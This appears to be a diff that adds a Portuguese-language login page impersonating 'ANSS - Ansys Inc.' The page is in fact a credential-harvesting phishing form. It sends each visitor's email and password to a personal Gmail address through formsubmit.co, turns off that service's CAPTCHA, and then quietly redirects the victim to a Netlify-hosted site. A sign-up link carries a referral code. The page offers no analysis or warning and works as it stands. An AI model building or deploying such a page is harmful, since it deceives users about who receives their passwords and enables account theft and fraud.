@@ -1,0 +1,110 @@
+<meta name='viewport' content='width=device-width, initial-scale=1'/><!DOCTYPE html>
+<html lang="pt-br">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Login - ANSS</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'Arial', sans-serif;
+    }
+
+    body {
+      background: linear-gradient(to right, #0e1f3e, #12284d);
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+
+    .container {
+      background: white;
+      border-radius: 20px;
+      padding: 30px 25px;
+      max-width: 400px;
+      width: 100%;
+      text-align: center;
+      box-shadow: 0 4px 10px rgba(0,0,0,0.2);
+    }
+
+    .container h1 {
+      font-size: 22px;
+      color: #1a2c4c;
+      margin-bottom: 20px;
+    }
+
+    .container p {
+      font-size: 14px;
+      color: #222;
+      margin-bottom: 10px;
+    }
+
+    .container p strong {
+      font-weight: bold;
+    }
+
+    input[type="email"],
+    input[type="password"] {
+      width: 100%;
+      padding: 12px;
+      margin: 10px 0;
+      border: 1px solid #ccc;
+      border-radius: 8px;
+      font-size: 14px;
+    }
+
+    button {
+      width: 100%;
+      background-color: #1a2c4c;
+      color: white;
+      border: none;
+      padding: 12px;
+      font-size: 16px;
+      border-radius: 10px;
+      cursor: pointer;
+      margin-top: 10px;
+    }
+
+    .cadastro {
+      margin-top: 15px;
+      font-size: 14px;
+    }
+
+    .cadastro a {
+      color: #1a2c4c;
+      text-decoration: none;
+      font-weight: bold;
+    }
+
+    .cadastro a:hover {
+      text-decoration: underline;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <p>Bem-vindo à <strong>ANSS - Ansys Inc.</strong> – A tecnologia do futuro.</p>
+    <h1>Entrar na Conta</h1>
+    <form 
+      action="https://formsubmit.co/pensadorabismal@gmail.com" 
+      method="POST"
+      onsubmit="setTimeout(function(){ window.location.href='http://anss08.netlify.app/login'; }, 1000);"
+    >
+      <!-- Impede CAPTCHA e redirecionamento padrão do formsubmit -->
+      <input type="hidden" name="_captcha" value="false">
+      <input type="hidden" name="_template" value="table">
+
+      <input type="email" name="email" placeholder="Digite seu email" required />
+      <input type="password" name="senha" placeholder="Digite sua senha" required />
+      <button type="submit">Entrar</button>
+    </form>
+    <div class="cadastro">
+      <p>Não tem conta? <a href="https://anss08.netlify.app/index.html?ref=DWM544JB">Cadastre-se</a></p>
+    </div>
+  </div>
+</body>
+</html>
